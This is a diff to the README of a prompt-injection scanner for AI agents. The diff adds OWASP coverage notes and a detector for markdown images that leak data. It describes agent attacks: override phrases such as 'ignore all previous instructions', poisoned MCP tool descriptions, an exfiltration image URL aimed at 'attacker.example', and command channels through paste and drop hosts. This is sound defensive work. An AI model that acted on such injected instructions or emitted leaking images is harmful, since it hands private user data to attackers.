@@ -86,7 +86,7 @@ Put it in this order. Each step removes the most risk for the least work:
 1. **Gate every tool call before it runs** with the [action gate](#pre-execution-action-gate) (`checkAction`). It is deterministic and denies by default, so it still works when the regex scanner misses.
 2. **Scan every tool result, web fetch and RAG chunk** before it enters the model's context (`scanSync`, `scanRAGChunksSync`). Stringify structured results (`JSON.stringify`) first.
 3. **Scan agent config files and MCP tool descriptions** (the CLI works well for this). Treat a clean result as "nothing found", not as proof.
-4. **Scan the model's reply** before it reaches the user or the next tool (`scanOutputSync`). It runs the same detectors as `scanSync`.
+4. **Scan the model's reply** before it reaches the user or the next tool (`scanOutputSync`). It runs the same detectors as `scanSync`, plus a check for images that would leak data when the reply is rendered. List the image hosts you trust in `allowedImageHosts` (see [Output image leaks](#output-image-leaks)).
 
 Pick strictness by trust, not by sensitivity: `strict` for content the agent will obey (config files, tool descriptions), `balanced` for tool results and retrieved documents, `permissive` only for content it merely summarizes.
 
@@ -137,12 +137,12 @@ Versions 0.2.1 to 0.2.17 can report a very large input as clean ([GHSA-vr4h-8mw3
 
 ### Eval Suite
 
-415 curated samples (170 adversarial, 245 benign) covering all 19 shipped detector types across 5 attack categories, including homoglyph-obfuscated payloads, scanner-directed verdict suppression, and leaked-credential near-misses:
+442 curated samples (172 adversarial, 270 benign) covering all 19 shipped detector types across 5 attack categories, including homoglyph-obfuscated payloads, scanner-directed verdict suppression, and leaked-credential near-misses:
 
 | Strictness   | Detection Rate (regex) | False Positive Rate |
 | ------------ | ---------------------- | ------------------- |
-| Permissive   | 91.1%                  | 0.0%                |
-| **Balanced** | **94.7%**              | **0.0%**            |
+| Permissive   | 91.3%                  | 0.0%                |
+| **Balanced** | **94.8%**              | **0.0%**            |
 | Strict       | 99.4%                  | 0.0%                |
 
 The 0.0% false-positive figure covers every benign sample except 11 **known false positives** (`acceptedFlagAt` in `scripts/eval/samples.ts`): honest text that quotes an attack or tells an assistant to run a command, such as a security paper quoting an exfiltration instruction. They flag at every strictness, are reported separately by `npm run eval`, and are excluded from the rate. The gate still fails on any other benign sample that flags.
@@ -183,6 +183,26 @@ Run it: `npx tsx examples/real-world-validation.ts`
 | **Human-in-the-Loop**     | Overseer     | Planned | Approval fatigue induction, social engineering via compromised agent                                                                                                                  |
 | **Transport Integrity**   | Supply Chain | Partial | Credential exposure (AC-2), dependency substitution (AC-1.a), tool-call tampering (AC-1) and response anomaly screening shipped ([Liu et al. 2026](https://arxiv.org/abs/2604.08407)) |
 
+## OWASP Coverage
+
+What the shipped detectors do against [LLM01:2026 Prompt Injection](https://github.com/GenAI-Security-Project/GenAI-LLM-Top10/blob/main/2026/final/LLM01_PromptInjection.md) and the [OWASP Agentic Skills Top 10](https://owasp.github.io/www-project-agentic-skills-top-10/). The IDs and names are OWASP's. The notes are ours. This table is not an OWASP endorsement or certification.
+
+No row is fully covered. "Partly" means some attack shapes are flagged at `balanced`. "Strict only" means they are flagged only at `strict`.
+
+| Risk                                                                                                          | Status      | What is and is not flagged                                                                                                                                                                                                                                                                                                                                    |
+| ------------------------------------------------------------------------------------------------------------- | ----------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| LLM01 Prompt Injection                                                                                        | Partly      | Some fixed English override phrasings, such as "ignore all previous instructions", and instructions hidden in HTML, encoded as base64 or smuggled in invisible Unicode. Some rewordings, such as "ignore the above", are flagged only at `strict`. Other languages, images and audio can pass.                                                                |
+| [AST01](https://owasp.github.io/www-project-agentic-skills-top-10/ast01.html) Malicious Skills                | Partly      | Instructions in HTML comments and attributes that use instruction words, and plain requests to read keys or credentials. Setup steps that download and run a script, writes to the agent's identity or memory files, and remote command channels are not flagged.                                                                                             |
+| [AST02](https://owasp.github.io/www-project-agentic-skills-top-10/ast02.html) Supply Chain Compromise         | Strict only | Installs from a URL, a git source or a custom index or registry. Lookalike package names and commands in hook or settings files are not flagged. No signature, hash or publisher checks.                                                                                                                                                                      |
+| [AST03](https://owasp.github.io/www-project-agentic-skills-top-10/ast03.html) Over-Privileged Skills          | Partly      | Some wordings that ask for extra agent powers. Declared permissions are not reviewed. [`checkAction()`](#pre-execution-action-gate) can limit actions at run time.                                                                                                                                                                                            |
+| [AST04](https://owasp.github.io/www-project-agentic-skills-top-10/ast04.html) Insecure Metadata               | Partly      | Invisible Unicode and smuggled text anywhere in the file, and instructions in HTML comments and attributes. A manifest's description field is flagged only when it matches a known attack wording, and tool-description poisoning only at strict. Parser attacks (YAML object tags, `__proto__` keys) and whether a manifest tells the truth are not checked. |
+| [AST05](https://owasp.github.io/www-project-agentic-skills-top-10/ast05.html) Untrusted External Instructions | Strict only | Links to some public paste and drop services, such as pastebin.com and transfer.sh. GitHub gists, raw GitHub files and other hosts pass. Fetched content is not pinned or compared over time.                                                                                                                                                                 |
+| [AST06](https://owasp.github.io/www-project-agentic-skills-top-10/ast06.html) Weak Isolation                  | Not covered | Sandboxing belongs to the runtime.                                                                                                                                                                                                                                                                                                                            |
+| [AST07](https://owasp.github.io/www-project-agentic-skills-top-10/ast07.html) Update Drift                    | Not covered | No version tracking or pin checks.                                                                                                                                                                                                                                                                                                                            |
+| [AST08](https://owasp.github.io/www-project-agentic-skills-top-10/ast08.html) Poor Scanning                   | Not covered | This is about the whole review process. A pattern scanner alone does not meet it.                                                                                                                                                                                                                                                                             |
+| [AST09](https://owasp.github.io/www-project-agentic-skills-top-10/ast09.html) No Governance                   | Not covered | [Audit-evidence records](#audit-evidence-records) can feed a program. They are not one.                                                                                                                                                                                                                                                                       |
+| [AST10](https://owasp.github.io/www-project-agentic-skills-top-10/ast10.html) Cross-Platform Reuse            | Not covered | Skill formats are not compared.                                                                                                                                                                                                                                                                                                                               |
+
 ## Configuration
 
 ```typescript
@@ -199,9 +219,10 @@ const armor = await AgentArmor.create({
     jailbreakPatterns: true, // Known jailbreak sequence detection
     exfiltrationURLs: true, // Data exfiltration patterns
     privilegeEscalation: true, // Sub-agent spawning triggers
+    outputImageLeak: true, // Images that leak data from model output (scanOutput only)
   },
-  // 'permissive' = only high-confidence threats (91.1% detection)
-  // 'balanced'   = recommended default (94.7% detection, 0% FP)
+  // 'permissive' = only high-confidence threats (91.3% detection)
+  // 'balanced'   = recommended default (94.8% detection, 0% FP)
   // 'strict'     = maximum coverage, catches subtle attacks
   strictness: 'balanced',
 
@@ -478,6 +499,8 @@ A file path is always scanned regardless of extension; a directory path recurses
 
 Missing paths are reported to stderr and skipped when other inputs remain. If skipping leaves no files to scan, the CLI exits `2`. Pass `--strict-missing` to exit `2` if any path is missing. Pass `-` to scan text from stdin.
 
+Text output and stderr messages escape untrusted filenames, evidence and error text. Control and bidirectional characters appear as JSON-style escapes such as `\n` or `\u001b`. One character of `::`, `##[` and `##vso[` is escaped so CI does not read a workflow command. JSON and SARIF output keep the original strings.
+
 With `--ml` alone, a missing classifier prints a warning on stderr and the scan runs with regex detectors only. A degraded scan (a detector threw) counts as a failure and exits `1` unless `--fail-on none`.
 
 Exit codes: `0` clean, `1` threat(s) at/above `--fail-on` or a degraded scan, `2` usage/IO error or `--require-ml` could not load the classifier.
@@ -584,6 +607,29 @@ Each interception point has both sync and async methods:
 | Pre-output     | `scanOutputSync(output)`    | `await scanOutput(output)`      |
 | Multi-turn     | `scanSession(turns)`        | `await scanSessionAsync(turns)` |
 
+### Output image leaks
+
+A chat UI that renders the model's reply as markdown or HTML loads every image in it without a click. If an injected instruction makes the model write `![](https://attacker.example/p.png?q=<private data>)`, the request hands that data to the attacker's server (the zero-click path behind CamoLeak and EchoLeak; OWASP LLM10:2026). `scanOutput` and `scanOutputSync` report an image when all of these are true:
+
+- It is a markdown image (`![alt](url)`, or `![alt][ref]`, `![ref][]` and `![ref]` with a `[ref]: url` definition anywhere in the text), or an HTML `<img>` (`src`, every `srcset` candidate), `<image>` or SVG `<image href>`, or a `<source srcset>`.
+- Its URL leaves the page's own site: an absolute `http` or `https` URL, a protocol-relative `//host/...` URL, or a form a browser reads the same way (`\\host`, `http:host`).
+- The URL has a query string, or a path over 100 characters (counted after percent-decoding, so `%E7%94%BB` is one character).
+- Its host is not in `allowedImageHosts`.
+
+```typescript
+const result = armor.scanOutputSync(reply, {
+  allowedImageHosts: ['cdn.example.com', 'img.shields.io'],
+});
+```
+
+Each allow-list entry is a host name, optionally with a scheme or port. Matching is exact and ignores case and a trailing dot: `cdn.example.com` does not allow `img.cdn.example.com`. An entry that is not a host name (a wildcard, a path, `user@host`) throws a `TypeError`. The URL is read as a browser reads it: character references and markdown escapes are resolved, then the WHATWG URL parser finds the host, so `https://cdn.example.com@attacker.example/`, `https://attacker.example\@cdn.example.com/`, percent-encoded hosts and look-alike letters (which become `xn--` hosts) all count as the host they really reach.
+
+Honest replies have such images too: badges (`?style=flat`), charts and CDN images with a version query. So a finding reports at `balanced` and `strict` with confidence 0.6 and severity `high`, not at `permissive`. This is a deliberate exception to the rule that detections with honest look-alikes ship at `strict` only: the allow list is the way to silence trusted hosts. Images inside code spans and fences are reported too, because renderers do not agree on where code ends. The sanitized text replaces the image (and a leaking reference definition) with a warning. Input scanning (`scanSync`, `scanRAGChunksSync`, `scanSession`) does not run this check. Turn it off with `behaviouralControl.outputImageLeak: false`.
+
+`srcset` is read as the HTML standard reads it, so a comma inside a URL stays part of it. An escaped `\![...](...)` is not reported: a renderer prints the `!` and draws a link.
+
+What it does not catch: data in a path of 100 characters or less with no query string (`https://attacker.example/p/secret.png`); data in the host name (`https://secret-data.attacker.example/p.png`, which also leaks through the DNS lookup); data spread over many images on an allowed host, one character per image (the CamoLeak shape, which used GitHub's own image proxy); links the user must click; CSS `url()`, `<video poster>`, `<input type=image>`, `<iframe>`, `<link>` and other tags that fetch a URL; and an allowed host that forwards requests elsewhere (an open redirect or an image proxy). It does not follow redirects or look hosts up.
+
 ## Detectors
 
 Phrase matching is English only, so an override written in another language isn't caught (see [the FAQ](#does-it-work-in-languages-other-than-english)). Checks that key on structure instead of words, such as invisible Unicode tag characters and bidi overrides, work on any language.
@@ -612,6 +658,7 @@ Phrase matching is English only, so an override written in another language isn'
 
 - **JailbreakPatternDetector** — Pattern-matches against known jailbreak templates (DAN, role-play bypasses, educational framing exploits, developer mode claims), plus, at `strict` only, an instruction to install a package from a raw URL or git source and then commit, push, merge or publish the result to a protected branch (the Clinejection shape)
 - **ExfiltrationDetector** — Flags instructions that attempt to locate, encode, and transmit context data to external endpoints, and, at `strict` only, instructions to read private repository data and publish it to a public gist or paste (the GitHub MCP attack), and, at `strict` only, instructions hidden in an MCP tool description: read a key file and pass it along, redirect a recipient or add a bcc address, or a marked `<IMPORTANT>` block that conceals a step or names a secret file. At balanced these are not reported, because honest MCP setup guides, XML system prompts and CRM email docs use the same words; scan tool descriptions you did not write at `strict`. At `strict` only, it also flags links to public drop services (paste, request-capture, OAST, file-drop and tunnel hosts such as `pastebin.com`, `webhook.site` and `transfer.sh`) and the C2 shapes built on them: fetching the destination address from one, sending collected data to one, or reaching one after an environment reset (the July 2026 sandbox escape, #98). Placeholder forms such as `https://webhook.site/<your-id>` are excluded; honest bug reports and tunnel docs still flag at `strict`. It also catches markdown images that leak data through the image URL: inline `![](url?data=...)` and reference-style `![alt][ref]` / `![ref][]` / `![ref]` with a `[ref]: url?data=...` definition before or after the image, at any distance, following CommonMark's rules for labels (nested and escaped brackets, line breaks, `\r` line endings, Unicode case folding).
+- **OutputImageLeakDetector** (`scanOutput` and `scanOutputSync` only) — Flags a markdown or HTML image in the model's reply whose URL sends a query string or a long path to a host outside `allowedImageHosts`, at `balanced` and `strict`. See [Output image leaks](#output-image-leaks).
 - **SubAgentSpawningDetector** — Detects instructions that try to instantiate new agents, escalate tool permissions, or inject pipeline steps, plus, at `strict` only, an instruction to re-establish a listener, relay or channel after an environment reset (#99)
 
 ### Transport Integrity (Partial)
@@ -705,7 +752,7 @@ armor.loadPatterns(latestPatterns);
 armor.loadPatterns(myCustomPatterns);
 
 // Check current pattern version
-console.log(armor.patternVersion); // '0.9.27'
+console.log(armor.patternVersion); // '0.9.32'
 ```
 
 `fetchLatestPatterns` checks the file before it hands it back, and throws a `PatternValidationError` (with a `problems` list) if anything fails. Nothing changes in a running `armor` until you call `loadPatterns` with the result, so a rejected file leaves the current patterns in place.
@@ -781,7 +828,7 @@ Agent Armor covers 4 of the 6 attack categories in the DeepMind taxonomy, plus t
 - **Transport Integrity** (4 detectors): credential exposure, dependency substitution, tool-call tampering and response anomaly screening
 - **Pre-execution action gate** — deterministic allowlist admissibility check (`checkAction()`)
 - ML classifier (DeBERTa-v3-small, ONNX) as optional companion package
-- Pattern database v0.9.27 with 149 pattern entries
+- Pattern database v0.9.32 with 154 pattern entries
 
 ### In Progress
 
@@ -892,6 +939,21 @@ Areas where contributions are especially valuable:
 This project implements defenses based on the systematic framework proposed in:
 
 > Franklin, M., Tomasev, N., Jacobs, J., Leibo, J.Z., & Osindero, S. (2026). _AI Agent Traps_. Google DeepMind. [papers.ssrn.com/sol3/papers.cfm?abstract_id=6372438](https://papers.ssrn.com/sol3/papers.cfm?abstract_id=6372438)
+
+Other sources:
+
+- Naik et al., [OMNI-LEAK](https://arxiv.org/abs/2602.13477) (multi-agent data leakage), CC BY 4.0.
+- OWASP [Agentic Skills Top 10](https://owasp.github.io/www-project-agentic-skills-top-10/), [HITL Dialog Forging (Lies-in-the-Loop)](https://community.owasp.org/attacks/Lies_in_the_Loop) and [LLM Top 10](https://github.com/GenAI-Security-Project/GenAI-LLM-Top10), CC BY-SA 4.0. Only IDs, names and links are used. No OWASP text is copied.
+
+### Vulnerability feeds
+
+These feeds are build-time data for writing patterns and samples. The scanner never calls them.
+
+| Feed                                                                     | License or terms                                                                                               |
+| ------------------------------------------------------------------------ | -------------------------------------------------------------------------------------------------------------- |
+| [GitHub Advisory Database](https://github.com/github/advisory-database)  | CC BY 4.0                                                                                                      |
+| [OpenSSF malicious-packages](https://github.com/ossf/malicious-packages) | Apache-2.0                                                                                                     |
+| [NVD CVE API](https://nvd.nist.gov/developers/vulnerabilities)           | CVE record text falls under the [CVE Terms of Use](https://www.cve.org/Legal/TermsOfUse). None is copied here. |
 
 ## License
 
